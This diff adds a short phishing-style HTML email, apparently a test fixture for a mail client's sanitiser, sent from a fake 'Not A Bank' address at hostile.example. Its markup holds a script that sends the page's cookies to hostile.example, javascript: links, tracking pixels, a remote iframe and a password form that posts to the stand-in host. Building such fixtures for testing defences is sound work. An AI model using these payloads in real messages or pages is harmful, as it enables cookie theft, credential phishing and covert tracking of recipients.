@@ -1,0 +1,13 @@
+From: Not A Bank <offers@hostile.example>
+To: me@pulse.example
+Subject: Your account
+Date: Thu, 17 Dec 2026 19:00:00 +0100
+Message-ID: <hostile-1@hostile.example>
+Content-Type: text/html; charset=utf-8
+
+<html><head><style>body { background: url(https://track.hostile.example/bg.gif) }</style>
+<script>document.location = "https://hostile.example/steal?c=" + document.cookie</script></head>
+<body onload="steal()"><p>Please <a href="javascript:steal()">verify</a> your account.</p>
+<img src="https://track.hostile.example/pixel.gif?u=me" width="1" height="1">
+<iframe src="https://hostile.example/frame"></iframe>
+<form action="https://hostile.example/login"><input type="password" name="p"></form></body></html>
